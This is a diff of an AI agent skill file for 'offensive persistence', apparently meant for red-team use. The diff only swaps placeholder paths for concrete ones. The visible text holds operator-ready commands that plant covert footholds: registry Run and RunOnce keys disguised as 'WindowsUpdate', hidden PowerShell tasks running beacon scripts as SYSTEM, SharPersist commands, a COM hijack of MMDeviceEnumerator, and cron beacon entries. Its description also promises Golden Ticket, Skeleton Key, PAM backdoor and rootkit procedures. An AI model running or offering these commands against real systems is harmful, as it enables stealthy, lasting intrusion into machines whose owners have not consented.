@@ -3,16 +3,16 @@ name: offensive-persistence
 description: "Comprehensive persistence tradecraft for authorized red team engagements covering Windows and Linux mechanisms. Windows techniques include registry Run/RunOnce keys, scheduled tasks, WMI event subscriptions, DLL search order hijacking, COM object hijacking, Startup folder drops, service creation, Security Support Provider (SSP) DLL injection, and Active Directory persistence (AdminSDHolder abuse, DCShadow, Golden Ticket, Silver Ticket, Skeleton Key, SID History injection). Linux techniques include cron and at jobs, systemd timers and services, SSH authorized_keys injection, shell profile backdoors (.bashrc/.bash_profile), PAM module backdoors, LD_PRELOAD hijacking, kernel module rootkits, web shells, and Git hook abuse. Provides operator-ready command sequences for SharPersist, Impacket ticketer, schtasks, sc.exe, crontab, and systemctl with OPSEC considerations for each method. Maps to MITRE ATT&CK T1547 (Boot or Logon Autostart), T1053 (Scheduled Task/Job), T1546 (Event Triggered Execution), T1556 (Modify Authentication Process), and sub-techniques. Includes detection indicators and a rapid engagement cheatsheet."
 ---
 
-<!-- archived from <DSH_HOME>/skills/security/offensive-persistence/SKILL.md on 2026-10-21 -->
-<!-- archived from <DSH_HOME>/skills/security/offensive-persistence/SKILL.md on 2026-10-21 -->
+<!-- archived from /root/.hermes/skills/security/offensive-persistence/SKILL.md on 2026-10-21 -->
+<!-- archived from /root/.hermes/skills/security/offensive-persistence/SKILL.md on 2026-10-21 -->
 
-<!-- archived from <DSH_HOME>/skills/security/offensive-persistence/SKILL.md on 2026-10-21 -->
+<!-- archived from /root/.hermes/skills/security/offensive-persistence/SKILL.md on 2026-10-21 -->
 
-> 归档卡：原目录 `<DSH_HOME>/skills/security/offensive-persistence`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('<DSH_HOME>/skills/security/offensive-persistence/…')`，不要相对 `references/legacy/` 解析。
-> 归档卡：原目录 `<DSH_HOME>/skills/security/offensive-persistence`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('<DSH_HOME>/skills/security/offensive-persistence/…')`，不要相对 `references/legacy/` 解析。
+> 归档卡：原目录 `/root/.hermes/skills/security/offensive-persistence`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/offensive-persistence/…')`，不要相对 `references/legacy/` 解析。
+> 归档卡：原目录 `/root/.hermes/skills/security/offensive-persistence`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/offensive-persistence/…')`，不要相对 `references/legacy/` 解析。
 
 
-> 归档卡：原目录 `<DSH_HOME>/skills/security/offensive-persistence`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('<DSH_HOME>/skills/security/offensive-persistence/…')`，不要相对 `references/legacy/` 解析。
+> 归档卡：原目录 `/root/.hermes/skills/security/offensive-persistence`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/offensive-persistence/…')`，不要相对 `references/legacy/` 解析。
 
 # Offensive Persistence
 
@@ -47,20 +47,20 @@ privilege levels.
 
 ```powershell
 # User-level persistence (HKCU, no admin required)
-reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "WindowsUpdate" /t REG_SZ /d "C:\Users\<USER>\payload.exe" /f
+reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "WindowsUpdate" /t REG_SZ /d "C:\Users\Public\payload.exe" /f
 
 # Machine-level persistence (HKLM, requires admin)
 reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" /v "SecurityHealth" /t REG_SZ /d "C:\Windows\Temp\svc.exe" /f
 
 # RunOnce -- executes once then deletes the key
-reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce" /v "Setup" /t REG_SZ /d "powershell -ep bypass -w hidden -f C:\Users\<USER>\init.ps1" /f
+reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce" /v "Setup" /t REG_SZ /d "powershell -ep bypass -w hidden -f C:\Users\Public\init.ps1" /f
 ```
 
 Using SharPersist for operational convenience:
 
 ```powershell
 # Add registry Run key persistence
-SharPersist.exe -t reg -c "C:\Users\<USER>\payload.exe" -a "" -k "hkcurun" -v "WindowsUpdate" -m add
+SharPersist.exe -t reg -c "C:\Users\Public\payload.exe" -a "" -k "hkcurun" -v "WindowsUpdate" -m add
 
 # List current registry persistence
 SharPersist.exe -t reg -k "hkcurun" -m list
@@ -96,10 +96,10 @@ They survive reboots and can run as SYSTEM or any specified user.
 schtasks /create /tn "Microsoft\Windows\Maintenance\SecurityScan" /tr "C:\Windows\Temp\svc.exe" /sc onstart /ru SYSTEM /f
 
 # Create a task that runs every 15 minutes
-schtasks /create /tn "CacheCleanup" /tr "powershell -ep bypass -w hidden -f C:\Users\<USER>\beacon.ps1" /sc minute /mo 15 /ru SYSTEM /f
+schtasks /create /tn "CacheCleanup" /tr "powershell -ep bypass -w hidden -f C:\Users\Public\beacon.ps1" /sc minute /mo 15 /ru SYSTEM /f
 
 # Create a task triggered by user logon
-schtasks /create /tn "OneDriveSync" /tr "C:\Users\<USER>\payload.exe" /sc onlogon /f
+schtasks /create /tn "OneDriveSync" /tr "C:\Users\Public\payload.exe" /sc onlogon /f
 ```
 
 SharPersist alternative: `SharPersist.exe -t schtask -c "C:\Windows\Temp\svc.exe" -n "SecurityScan" -m add -o logon`
@@ -202,7 +202,7 @@ chain by writing to HKCU, which takes precedence over HKLM entries.
 
 # Hijack a COM object used by explorer.exe
 # CLSID {BCDE0395-E52F-467C-8E3D-C4579291692E} -- MMDeviceEnumerator
-New-Item -Path "HKCU:\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" -Value "C:\Users\<USER>\payload.dll" -Force
+New-Item -Path "HKCU:\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" -Value "C:\Users\Public\payload.dll" -Force
 New-ItemProperty -Path "HKCU:\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" -Name "ThreadingModel" -Value "Both" -Force
 ```
 
@@ -326,7 +326,7 @@ lost on reboot and modifies LSASS on the DC itself.
 ```bash
 # User-level cron (no root required)
 crontab -e
-# Add: */15 * * * * <WORKDIR>/.config/update.sh
+# Add: */15 * * * * /home/user/.config/update.sh
 
 # System-level cron (requires root)
 echo '*/15 * * * * root /opt/.cache/beacon.sh' >> /etc/crontab
